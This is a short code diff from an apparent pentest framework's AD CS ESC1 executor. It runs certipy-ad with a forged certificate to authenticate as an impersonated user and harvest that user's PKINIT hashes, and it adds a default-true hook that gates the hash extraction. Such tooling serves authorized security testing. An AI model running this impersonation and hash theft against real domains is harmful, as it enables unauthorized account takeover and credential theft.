@@ -34,6 +34,10 @@ class ADCSRequestExecutor(ADCSESC1Executor):
     template_default = ""
     template_description = ""
 
+    def _auth_binding_ok(self, output, cfg, v):
+        """Allow a recipe to demand evidence of the certificate's mapped identity."""
+        return True
+
     def param_specs(self, ctx, finding):
         return [replace(spec,
                         recommended=(finding.entity or {}).get("template")
@@ -130,8 +134,10 @@ class ADCSRequestExecutor(ADCSESC1Executor):
         argv = ["certipy-ad", "auth", "-pfx", pfx, "-dc-ip", cfg.dc_ip]
         res = ctx.runner.run(argv, timeout=cfg.tool_timeout_s, cwd=str(out_dir))
         output = (res.stdout or "") + (res.stderr or "")
-        artifact["_reveal"].extend(pkinit_hashes(self.technique, v["impersonate"], output))
-        auth_ok = res.returncode == 0 and bool(_RE_AUTH_OK.search(output))
+        auth_ok = (res.returncode == 0 and bool(_RE_AUTH_OK.search(output))
+                   and self._auth_binding_ok(output, cfg, v))
+        if auth_ok:
+            artifact["_reveal"].extend(pkinit_hashes(self.technique, v["impersonate"], output))
         ccache = self._parse_ccache(output, out_dir)
         ctx._pending_teardown["ccache"] = ccache
         record("cert_auth", argv, res, auth_ok)
